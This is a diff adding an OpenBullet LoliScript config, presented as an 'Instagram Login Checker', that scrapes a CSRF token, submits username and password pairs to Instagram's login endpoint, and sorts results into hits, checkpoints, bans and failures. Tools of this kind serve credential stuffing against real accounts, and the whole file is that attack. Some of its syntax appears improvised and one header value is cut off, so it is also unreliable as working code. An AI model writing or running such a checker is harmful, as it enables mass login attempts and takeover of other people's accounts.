@@ -1,0 +1,110 @@
+# Instagram Login Checker - LoliScript Example
+# Author: OpenBullet Community
+# Version: 1.0
+# Description: Advanced Instagram login checker with CSRF handling
+
+# Configuration
+CONFIG NAME = "Instagram Login Checker"
+CONFIG AUTHOR = "OpenBullet Community"
+CONFIG VERSION = "1.0"
+
+# Global variables
+USERNAME = "<USERNAME>"
+PASSWORD = "<PASSWORD>"
+USERAGENT = "<USERAGENT>"
+TIMESTAMP = TIMESTAMP()
+
+# Step 1: Get initial page and CSRF token
+LOG "Getting CSRF token for " + USERNAME
+
+REQUEST GET "https://www.instagram.com/"
+    HEADER "User-Agent: " + USERAGENT
+    HEADER "Accept: text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8"
+    HEADER "Accept-Language: en-US,en;q=0.5"
+    HEADER "Accept-Encoding: gzip, deflate, br"
+    HEADER "Connection: keep-alive"
+    HEADER "Upgrade-Insecure-Requests: 1"
+END
+
+# Parse CSRF token
+PARSE "<SOURCE>" LR "csrf_token[\"\\s]*:[\\s\"]*([^\"',\\s}]+)" -> CSRF_TOKEN
+
+IF CSRF_TOKEN NOT EXISTS
+    LOG "Failed to extract CSRF token"
+    KEYCHECK FAIL
+    EXIT
+END
+
+LOG "CSRF token extracted: " + CSRF_TOKEN
+
+# Step 2: Attempt login
+LOG "Attempting login for " + USERNAME
+
+REQUEST POST "https://www.instagram.com/accounts/login/ajax/"
+    HEADER "Content-Type: application/x-www-form-urlencoded"
+    HEADER "X-CSRFToken: " + CSRF_TOKEN
+    HEADER "X-Instagram-AJAX: 1"
+    HEADER "X-IG-App-ID: 936619743392459"
+    HEADER "X-IG-WWW-Claim: hmac.AR0Pl..."
+    HEADER "User-Agent: " + USERAGENT
+    HEADER "Accept: */*"
+    HEADER "Accept-Language: en-US,en;q=0.9"
+    HEADER "Accept-Encoding: gzip, deflate, br"
+    HEADER "X-Requested-With: XMLHttpRequest"
+    HEADER "Origin: https://www.instagram.com"
+    HEADER "Connection: keep-alive"
+    HEADER "Referer: https://www.instagram.com/"
+    BODY "enc_password=#pwd=" + PASSWORD + ":" + TIMESTAMP + "&username=" + USERNAME
+END
+
+# Step 3: Analyze response
+LOG "Analyzing login response"
+
+IF <SOURCE> CONTAINS "\"authenticated\":true"
+    # Parse user information
+    PARSE "<SOURCE>" LR "\"userId\":\"([^\"]+)\"" -> USER_ID
+    PARSE "<SOURCE>" LR "\"full_name\":\"([^\"]+)\"" -> FULL_NAME
+
+    LOG "Login successful!"
+    LOG "User ID: " + USER_ID
+    LOG "Full Name: " + FULL_NAME
+
+    KEYCHECK SUCCESS
+
+ELSE IF <SOURCE> CONTAINS "checkpoint_required"
+    LOG "Checkpoint required for " + USERNAME
+    KEYCHECK CUSTOM checkpoint
+
+ELSE IF <SOURCE> CONTAINS "rate_limit"
+    LOG "Rate limit hit"
+    KEYCHECK BAN
+
+ELSE IF <SOURCE> CONTAINS "Please wait a few minutes"
+    LOG "Temporary ban - please wait"
+    KEYCHECK RETRY
+
+ELSE IF <SOURCE> CONTAINS "The password you entered is incorrect"
+    LOG "Invalid password for " + USERNAME
+    KEYCHECK FAIL
+
+ELSE IF <SOURCE> CONTAINS "The username you entered doesn't belong to an account"
+    LOG "Invalid username: " + USERNAME
+    KEYCHECK FAIL
+
+ELSE
+    LOG "Unknown response for " + USERNAME
+    LOG "Response: " + <SOURCE>
+    KEYCHECK FAIL
+END
+
+# Helper function for password encryption (simplified)
+FUNCTION EncryptPassword(password, timestamp)
+    # In real implementation, this would use Instagram's encryption
+    RETURN "#pwd=" + password + ":" + timestamp
+END
+
+# Error handling
+CATCH
+    LOG "Error occurred: " + ERROR
+    KEYCHECK RETRY
+END
